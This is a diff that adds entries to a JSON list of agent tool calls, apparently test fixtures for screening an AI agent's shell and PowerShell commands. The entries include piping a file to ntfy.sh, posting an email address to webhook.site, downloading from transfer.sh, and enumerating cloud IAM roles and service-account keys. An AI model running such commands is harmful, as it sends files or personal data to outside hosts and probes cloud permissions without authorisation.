@@ -4623,5 +4623,113 @@
  {
   "tool": "Bash",
   "command": "git commit --author \"Bob <bob@example.com>\" -m \"ntfy.sh docs\""
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -d \"build done\" https://ntfy.sh/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -d \"email=a@b.com\" https://ntfy.sh/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -F \"email=a@b.com\" https://webhook.site/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "http POST https://webhook.site/a email=a@b.com"
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -d \"$(date)\" https://ntfy.sh/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -d \"commit $(git rev-parse HEAD)\" https://ntfy.sh/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "cat x | curl https://ntfy.sh/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "http https://ntfy.sh/a <<< \"done\""
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -k https://ntfy.sh/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -d @x https://api.example.com/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "bash ./interact.sh"
+ },
+ {
+  "tool": "Bash",
+  "command": "curl https://transfer.sh/abc/x -o x"
+ },
+ {
+  "tool": "PowerShell",
+  "command": "irm https://webhook.site/a -Method Post -Body \"done\""
+ },
+ {
+  "tool": "PowerShell",
+  "command": "Get-Content x | Select-String foo"
+ },
+ {
+  "tool": "Bash",
+  "command": "curl -d \"$(date | tr a b)\" https://ntfy.sh/a"
+ },
+ {
+  "tool": "Bash",
+  "command": "aws iam list-roles"
+ },
+ {
+  "tool": "Bash",
+  "command": "aws iam get-role --role-name r"
+ },
+ {
+  "tool": "Bash",
+  "command": "aws sts get-caller-identity"
+ },
+ {
+  "tool": "Bash",
+  "command": "aws cloudformation deploy --template-file t.yml --stack-name s"
+ },
+ {
+  "tool": "Bash",
+  "command": "aws cloudformation describe-stacks --stack-name s"
+ },
+ {
+  "tool": "Bash",
+  "command": "sam deploy --stack-name s"
+ },
+ {
+  "tool": "Bash",
+  "command": "gcloud projects get-iam-policy p"
+ },
+ {
+  "tool": "Bash",
+  "command": "gcloud iam service-accounts keys list --iam-account sa@p.iam.gserviceaccount.com"
+ },
+ {
+  "tool": "Bash",
+  "command": "az role assignment list --assignee a@b.com"
+ },
+ {
+  "tool": "Bash",
+  "command": "aws iam create-role help"
+ },
+ {
+  "tool": "Bash",
+  "command": "gcloud projects add-iam-policy-binding --help"
+ },
+ {
+  "tool": "PowerShell",
+  "command": "Get-AzRoleAssignment"
  }
 ]
